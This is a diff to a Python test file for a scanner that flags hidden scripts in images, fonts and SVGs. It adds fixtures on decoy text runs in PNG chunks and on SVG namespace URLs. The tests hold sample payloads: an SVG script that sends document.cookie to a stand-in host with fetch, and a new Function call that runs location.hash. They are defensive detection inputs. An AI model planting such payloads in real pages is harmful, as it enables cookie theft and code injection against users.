@@ -59,7 +59,15 @@ GIF = (
     + b"\x2c\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x02\x44\x01\x00"
     + b"\x3b"
 )
-FONT = b"wOF2\x00\x01\x00\x00" + struct.pack(">I", 2048) + b"\x00\x01" + bytes(34) + noise(2000)
+# A WOFF2 font: its header (2,048 bytes, one table, 1,998 bytes of compressed data), a table
+# directory of one `head` entry (flags 1, origLength 54) and the compressed data.
+FONT = (
+    b"wOF2\x00\x01\x00\x00"
+    + struct.pack(">IHHII", 2048, 1, 0, 54, 1998)
+    + bytes(24)
+    + b"\x01\x36"
+    + noise(1998)
+)
 WASM = b"\x00asm\x01\x00\x00\x00" + b"\x01\x04\x01\x60\x00\x00"
 PDF = b"%PDF-1.4\n1 0 obj<<>>endobj\ntrailer<<>>\n%%EOF\n"
 ELF = b"\x7fELF\x02\x01\x01" + noise(500)
@@ -285,11 +293,17 @@ def test_a_huge_svg_is_not_read(monkeypatch: pytest.MonkeyPatch) -> None:
     assert svg_script(b"<svg><script>x</script></svg>") is None
 
 
-def test_embedded_runs_are_read_up_to_a_limit() -> None:
+def test_embedded_runs_past_the_limit_are_read_joined() -> None:
+    """The first `MAX_RUNS` printable runs are read one by one, the rest joined (fix loop F6:
+    until then decoy runs hid a script after them). In a chunk that holds no text (here an
+    unknown ancillary `prVt`), only the runs say where a script is."""
     runs = b"".join(b"\x00" + b"a" * 300 for _ in range(MAX_RUNS)) + b"\x00" + JS * 3
-    image = PNG[:33] + chunk(b"tEXt", runs) + PNG[33:]
-    assert mismatch({"a.png": image}) == []
+    image = PNG[:33] + chunk(b"prVt", runs) + PNG[33:]
+    ((severity, _, why),) = mismatch({"a.png": image})
+    assert severity is Severity.MEDIUM and "its bytes hold JavaScript code" in why
     assert mismatch({"a.png": PNG[:33] + chunk(b"tEXt", JS * 3) + PNG[33:]}) != []
+    plain = b"".join(b"\x00" + b"a" * 300 for _ in range(MAX_RUNS * 2))
+    assert mismatch({"a.png": PNG[:33] + chunk(b"prVt", plain) + PNG[33:]}) == []
 
 
 def test_a_file_disguised_file_reports_is_left_to_it() -> None:
@@ -334,3 +348,30 @@ def test_a_partial_read_s_omitted_files_are_not_walked() -> None:
         ),
     )
     assert mismatch(tree) == []
+
+
+def test_an_interactive_svg_s_namespace_url_is_no_network() -> None:
+    # Review fix: a flame graph's `createElementNS("http://www.w3.org/2000/svg", ...)` read as
+    # "network" (any `http://` URL), so a plain `.svg` was MEDIUM on every release.
+    script = (
+        b'var svgns = "http://www.w3.org/2000/svg";\n'
+        b'var r = document.createElementNS(svgns, "rect");\n'
+        b'r.setAttributeNS("http://www.w3.org/1999/xlink", "href", "#a");\n'
+        b"function s(e){return e|sh}\n"  # minified code, not a shell pipe
+    )
+    svg = b"<svg xmlns='http://www.w3.org/2000/svg'><script><![CDATA[" + script
+    found = svg_script(svg + b"]]></script></svg>")
+    assert found is not None and found.capabilities == ()
+    assert [s for s, _, _ in mismatch({"docs/flamegraph.svg": svg + b"]]></script></svg>"})] == [
+        Severity.LOW
+    ]
+    loud = svg + b'fetch("https://example.invalid/c?" + document.cookie)]]></script></svg>'
+    assert [s for s, _, _ in mismatch({"docs/flamegraph.svg": loud})] == [Severity.MEDIUM]
+
+
+def test_the_global_object_lookup_is_no_dynamic_code() -> None:
+    svg = b"<svg><script>var g = this || new Function('return this')();</script></svg>"
+    found = svg_script(svg)
+    assert found is not None and found.capabilities == ()
+    run = svg_script(b"<svg><script>new Function(location.hash.slice(1))();</script></svg>")
+    assert run is not None and run.capabilities == (("dynamic code", "new Function("),)
